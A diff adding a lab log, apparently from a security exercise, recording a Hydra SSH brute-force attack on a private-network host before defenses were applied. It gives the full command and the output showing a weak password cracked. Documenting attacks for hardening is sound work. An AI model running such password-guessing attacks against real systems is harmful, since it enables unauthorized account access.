@@ -1,0 +1,16 @@
+# Saída do Hydra durante o ataque ANTES das defesas
+# Comando: hydra -l labuser -P wordlists/weak_passwords.txt -t 4 -f -V ssh://192.168.56.101
+
+Hydra v9.4 (c) 2022 by van Hauser/THC & David Maciejak
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-06-22 14:03:00
+
+[DATA] max 4 tasks per 1 server, overall 4 tasks, 20 login tries (l:1/p:20)
+[DATA] attacking ssh://192.168.56.101:22/
+[ATTEMPT] target 192.168.56.101 - login "labuser" - pass "123456"        - 1 of 20
+[ATTEMPT] target 192.168.56.101 - login "labuser" - pass "password"      - 2 of 20
+[ATTEMPT] target 192.168.56.101 - login "labuser" - pass "senha123"      - 3 of 20
+[22][ssh] host: 192.168.56.101   login: labuser   password: senha123
+[STATUS] attack finished for 192.168.56.101 (valid pair found)
+
+1 of 1 target successfully completed, 1 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-06-22 14:03:08
